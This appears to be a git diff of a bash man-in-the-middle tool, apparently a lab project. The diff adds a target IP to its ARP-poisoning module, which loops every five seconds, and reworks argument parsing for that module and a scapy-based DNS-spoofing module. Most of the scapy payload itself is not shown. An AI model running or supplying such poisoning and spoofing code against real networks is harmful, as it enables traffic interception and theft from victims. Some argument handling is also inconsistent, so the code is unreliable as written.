@@ -5,7 +5,7 @@ usage() {
     echo "Usage: $0 (arp|dns|ssl) [OPTIONS]"
     echo ""
     echo "Module specific usage:"
-    echo "  $0 arp <victim ip> [--dryrun]"
+    echo "  $0 arp <victim ip> <target ip> [--dryrun]"
     echo "  $0 dns --domain <X> --spoof-ip <Y> --interface <iface> [--dryrun]"
     echo "  $0 ssl [--dryrun]" # Placeholder for now
     echo ""
@@ -15,6 +15,7 @@ usage() {
     echo ""
     echo "arp options:"
     echo "  <victim ip>    Required victim to poison"
+    echo "  <target ip>    Required target to poison"
 }
 
 handleHelp() {
@@ -91,6 +92,11 @@ validateModuleArguments() {
                 echo "Error: arp requires a victim ip"
                 return 1
             fi
+
+            # if [ "$#" -lt 4 ]; then
+            #     echo "Error: arp requires a target ip"
+            #     return 1
+            # fi
             ;;
 
         dns)
@@ -147,11 +153,11 @@ poisonThroughScapy() {
     local victimIP="$1"
     local victimMAC="$2"
     local localMAC="$3"
-    local targetWebsite="10.10.10.30"
+    local target="$4"
 
     checkPythonDependency || exit 1
 
-    python3 - "$victimIP" "$victimMAC" "$localMAC" "$targetWebsite" <<'PYTHON'
+    python3 - "$victimIP" "$victimMAC" "$localMAC" "$target" <<'PYTHON'
 import scapy.all as scapy
 from scapy.all import ARP
 import sys
@@ -192,105 +198,9 @@ arpPoison() {
         echo "Error: Could not retrieve victim MAC address"
         return 1
     fi
-    poisonThroughScapy "$victimIP" "$victimMAC" "$localMAC"
+    poisonThroughScapy "$victimIP" "$victimMAC" "$localMAC" "$target"
 }
 
-main() {
-    local module=""
-    local value=""
-    local targetDomain=""
-    local spoofIP=""
-    local interface=""
-    local dryRun=false
-
-    # Check if help was requested
-    handleHelp "$@"
-
-    # Check if any arguments were provided
-    if [ "$#" -eq 0 ]; then
-        usage
-        exit 1
-    fi
-
-    # Check if any flag is passed before a module
-    if [[ "$1" == -* ]]; then
-        echo "Error: Expected a module, received option $1"
-        usage
-        exit 1
-    fi
-
-    # Extract and validate the module
-    module="$1"
-    validateModule "$module" || exit 1
-    shift
-
-    # Extract module specific positional arguments
-    case "$module" in
-        arp)
-            if [ "$#" -gt 0 ] && [[ "$1" != -* ]]; then
-                value="$1"
-                shift
-            fi
-            ;;
-
-        dns)
-            # TODO: Add dns parameter validation
-            ;;
-
-        ssl)
-            # TODO: Add ssl parameter validation
-            ;;
-    esac
-
-    # Validate remaining general flags
-    validateGeneralFlags "$@" || exit 1
-
-    validateModuleArguments "$module" "$value" || exit 1
-
-    # Display validated configuration
-    echo "Selected module: $module"
-    echo "Value: $value"
-    echo "Dry run: $dryRun"
-
-    # Module execution will go here
-    case "$module" in
-    arp)
-        if [ "$dryRun" = true ]; then
-            echo "[DRY RUN] Would ARP Poison the given IP"
-            return 0
-        fi
-
-        echo "Executing periodic ARP Poisoning..."
-        
-        checkDependency ip || exit 1
-        checkDependency python3 || exit 1
-
-        while true; do    
-            arpPoison "$value"
-            sleep 5
-        done
-        ;;
-
-    dns)
-        if [ "$dryRun" = true ]; then
-            echo "[DRY RUN] Would DNS spoof the domain"
-            return 0
-        fi
-
-        echo "Executing DNS spoofing"
-
-        checkDependency python3 || exit 1
-        dnsSpoof "$targetDomain" "$spoofIP" "$interface"
-
-        ;;
-
-    ssl)
-        echo "Executing SSL"
-
-        # TODO: SSL checks and execution
-        ;;
-esac
-}
 
 # Surprise surprise: creates python script through scapy to perform the dns spoofing
 dnsSpoofThroughScapy() {
@@ -347,6 +257,108 @@ dnsSpoof() {
     local interface="$3"
     echo "DNS spoofing $targetDomain -> $spoofIP -> $interface"
     dnsSpoofThroughScapy "$targetDomain" "$spoofIP" "$interface"
+}
+
+main() {
+    local module=""
+    local value=""
+    local targetDomain=""
+    local spoofIP=""
+    local target=""
+    local interface=""
+    local dryRun=false
+
+    # Check if help was requested
+    handleHelp "$@"
+
+    # Check if any arguments were provided
+    if [ "$#" -eq 0 ]; then
+        usage
+        exit 1
+    fi
+
+    # Check if any flag is passed before a module
+    if [[ "$1" == -* ]]; then
+        echo "Error: Expected a module, received option $1"
+        usage
+        exit 1
+    fi
+
+    # Extract and validate the module
+    module="$1"
+    validateModule "$module" || exit 1
+    shift
+
+    # Extract module specific positional arguments
+    case "$module" in
+        arp)
+            if [ "$#" -gt 0 ] && [[ "$1" != -* ]]; then
+                value="$1"
+                target="$2"
+                shift 2
+            fi
+            ;;
+
+        dns)
+            # TODO: Add dns parameter validation
+            ;;
+
+        ssl)
+            # TODO: Add ssl parameter validation
+            ;;
+    esac
+
+    # Validate remaining general flags
+    validateGeneralFlags "$@" || exit 1
+
+    validateModuleArguments "$module" "$value" || exit 1
+
+    # Display validated configuration
+    echo "Selected module: $module"
+    echo "Value: $value"
+    echo "Target domain: $targetDomain"
+    echo "Spoof IP: $spoofIP"
+    echo "Interface: $interface"
+    echo "Dry run: $dryRun"
+
+    # Module execution will go here
+    case "$module" in
+        arp)
+            if [ "$dryRun" = true ]; then
+                echo "[DRY RUN] Would ARP Poison the given IP"
+                return 0
+            fi
+
+            echo "Executing periodic ARP Poisoning..."
+            
+            checkDependency ip || exit 1
+            checkDependency python3 || exit 1
+
+            while true; do    
+                arpPoison "$value" "$target"
+                sleep 5
+            done
+            ;;
+
+        dns)
+            if [ "$dryRun" = true ]; then
+                echo "[DRY RUN] Would DNS spoof the domain"
+                return 0
+            fi
+
+            echo "Executing DNS spoofing"
+
+            checkDependency python3 || exit 1
+            dnsSpoof "$targetDomain" "$spoofIP" "$interface"
+
+            ;;
+
+        ssl)
+            echo "Executing SSL"
+
+            # TODO: SSL checks and execution
+            ;;
+    esac
 }
 
 main "$@"
